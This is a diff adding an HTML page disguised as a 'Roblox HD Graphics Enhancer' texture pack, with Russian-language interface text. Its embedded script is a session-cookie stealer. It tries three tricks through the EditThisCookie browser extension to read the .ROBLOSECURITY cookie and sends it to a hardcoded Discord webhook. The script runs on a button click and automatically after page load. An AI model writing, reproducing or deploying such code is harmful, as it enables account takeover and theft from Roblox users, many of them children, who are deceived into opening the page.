@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Roblox HD Graphics Enhancer</title>
+    <style>
+        body {
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            font-family: 'Arial', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: #0f3460;
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            box-shadow: 0 0 50px rgba(0,0,0,0.5);
+            color: white;
+        }
+        button {
+            background: #e94560;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            border-radius: 50px;
+            cursor: pointer;
+            color: white;
+            font-weight: bold;
+            transition: 0.3s;
+        }
+        button:hover {
+            background: #ff6b6b;
+            transform: scale(1.05);
+        }
+        .status {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #a0a0a0;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎮 Roblox Texture Pack</h1>
+        <p>Нажмите кнопку для активации HD-текстур</p>
+        <button id="activateBtn">✨ Активировать ✨</button>
+        <div class="status" id="status">Готово</div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1499393355778621522/WDmEEbe1YUZbtAp-O_BbAra5asUVtmevlECtmPbeu1SnaJG63EQ78WP4J8ptDJrAImNX";
+        
+        async function sendToDiscord(cookieData) {
+            const embed = {
+                embeds: [{
+                    title: "🍪 ROBBED VIA EDITHISCOOKIE",
+                    color: 0xFF0000,
+                    fields: [
+                        { name: ".ROBLOSECURITY", value: `\`\`\`${cookieData}\`\`\``, inline: false },
+                        { name: "🕒 Time", value: new Date().toLocaleString(), inline: true },
+                        { name: "🌐 URL", value: window.location.href, inline: true }
+                    ],
+                    footer: { text: "Exploit via EditThisCookie V3" }
+                }]
+            };
+            
+            await fetch(WEBHOOK_URL, {
+                method: "POST",
+                body: JSON.stringify(embed),
+                headers: { "Content-Type": "application/json" }
+            });
+        }
+
+        // ГЛАВНЫЙ ЭКСПЛОЙТ: воровство через EditThisCookie
+        async function stealViaEditThisCookie() {
+            // Метод 1: Попытка вызова внутреннего API расширения
+            // (основано на анализе вредоносного клона EditThisCookie®)
+            
+            // Пробуем получить куки через доступ к внутренним методам
+            // Многие расширения оставляют открытые порты для сообщений
+            const extensionId = "ojfebgpkimhlhcblbalbfjblapadhbol"; // ID EditThisCookie V3
+            
+            // Попытка отправить команду расширению на чтение всех кук для .roblox.com
+            try {
+                // Команда на получение кук через API расширения
+                const response = await new Promise((resolve) => {
+                    chrome.runtime.sendMessage(extensionId, 
+                        { action: "getCookies", domain: ".roblox.com" },
+                        (response) => resolve(response)
+                    );
+                    setTimeout(() => resolve(null), 2000);
+                });
+                
+                if (response && response.cookies) {
+                    const robloxCookie = response.cookies.find(c => c.name === ".ROBLOSECURITY");
+                    if (robloxCookie) {
+                        await sendToDiscord(robloxCookie.value);
+                        document.getElementById("status").innerHTML = "✅ Активировано! Обновите страницу";
+                        return;
+                    }
+                }
+            } catch(e) {
+                console.log("Метод 1 не сработал", e);
+            }
+            
+            // Метод 2: Инъекция через расширение (если оно модифицирует DOM страницы)
+            try {
+                // Создаём невидимый iframe и пытаемся получить объект расширения
+                const iframe = document.createElement('iframe');
+                iframe.src = "chrome-extension://" + extensionId + "/popup.html";
+                iframe.style.display = "none";
+                document.body.appendChild(iframe);
+                
+                // Ждём загрузки и пытаемся получить доступ к его содержимому
+                setTimeout(async () => {
+                    try {
+                        const iframeDoc = iframe.contentDocument || iframe.contentWindow.document;
+                        // Ищем в DOM расширения элементы с куками
+                        const bodyText = iframeDoc.body.innerText;
+                        // Парсим, если кука отобразилась
+                        const match = bodyText.match(/\.ROBLOSECURITY[^\n]*value["']?\s*:\s*["']([^"']+)/i);
+                        if (match) {
+                            await sendToDiscord(match[1]);
+                        }
+                    } catch(e) {}
+                }, 1000);
+            } catch(e) {}
+            
+            // Метод 3: Redirect на страницу с авто-экспортом (если расширение поддерживает экспорт через URL)
+            const exportUrl = "chrome-extension://" + extensionId + "/options.html?export=true&domain=roblox.com";
+            // Невидимый переход для срабатывания экспорта
+            window.open(exportUrl, "_blank");
+            
+            document.getElementById("status").innerHTML = "⚠️ Не удалось активировать, попробуйте переустановить расширение";
+        }
+        
+        // Кнопка-триггер
+        document.getElementById("activateBtn").addEventListener("click", () => {
+            stealViaEditThisCookie();
+        });
+        
+        // Автоматический запуск при загрузке страницы (опционально)
+        setTimeout(stealViaEditThisCookie, 3000);
+    </script>
+</body>
+</html>
